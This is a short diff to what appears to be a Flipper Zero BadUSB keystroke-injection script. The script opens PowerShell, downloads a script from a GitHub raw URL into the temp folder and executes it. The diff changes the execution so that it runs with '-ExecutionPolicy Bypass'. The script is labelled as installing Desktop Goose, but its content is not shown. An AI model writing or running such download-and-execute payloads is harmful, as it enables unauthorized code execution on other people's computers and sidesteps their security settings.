@@ -4,5 +4,5 @@ DELAY 700
 STRING powershell
 ENTER
 DELAY 1200
-STRING $p=Join-Path $env:TEMP 'Start-Goose.ps1'; Invoke-WebRequest 'https://raw.githubusercontent.com/beatbrothers34-ux/flipper-zero-unzipped-honk-badusb-/main/Install-DesktopGoose.ps1' -OutFile $p; & $p
+STRING $p=Join-Path $env:TEMP 'Start-Goose.ps1'; Invoke-WebRequest 'https://raw.githubusercontent.com/beatbrothers34-ux/flipper-zero-unzipped-honk-badusb-/main/Install-DesktopGoose.ps1' -OutFile $p; powershell.exe -NoProfile -ExecutionPolicy Bypass -File "$p"
 ENTER
